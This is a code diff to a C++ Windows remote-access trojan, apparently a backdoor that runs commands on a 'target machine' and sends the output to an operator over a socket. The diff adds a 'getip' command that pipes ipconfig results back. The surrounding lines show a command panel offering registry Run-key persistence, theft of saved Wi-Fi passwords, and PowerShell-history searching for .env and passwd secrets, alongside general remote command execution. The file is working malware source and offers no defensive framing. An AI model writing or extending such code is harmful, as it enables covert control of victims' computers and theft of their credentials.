@@ -84,6 +84,7 @@ int main() {
     addRow("rg_persist", "Add Registry Run key persistence");
     addRow("wifi", "List saved Wi-Fi SSIDs + passwords");
     addRow("histenum", "List keywords (.env/passwd...) from PS history");
+    addRow("getip", "List all IP interfaces on the target machine");
     addRow("show cmd", "List this command panel");
     addRow("exit", "Terminate the connection");
     banner += cyan + "-------------------------------------------------------\r\n";
@@ -669,6 +670,24 @@ int main() {
 
         }
 
+        if (cleanCommand == "getip") {
+            FILE* newPipe = _popen("ipconfig | findstr /i IPv4", "r");
+            string prompt = returnPrompt();
+
+            if (newPipe != NULL) {
+                char outputBuffer[1024];
+
+                while (fgets(outputBuffer, sizeof(outputBuffer), newPipe)) {
+                send(sock, outputBuffer, strlen(outputBuffer), 0);
+            }
+
+            _pclose(newPipe);
+            
+            send(sock, prompt.c_str(), prompt.length(), 0);
+            continue;
+            }
+        }
+
         FILE* pipe = _popen(commandBuffer, "r");
         if (pipe != NULL) {
             char outputBuffer[1024];
@@ -754,6 +773,7 @@ string returnCommandPannel() {
     addRow("rg_persist", "Add Registry Run key persistence");
     addRow("wifi", "List saved Wi-Fi SSIDs + passwords");
     addRow("histenum", "List keywords (.env/passwd...) from PS history");
+    addRow("getip", "List all IP interfaces on the target machine");
     addRow("show cmd", "List this command panel");
     addRow("exit", "Terminate the connection");
     banner += cyan + "-------------------------------------------------------\r\n";
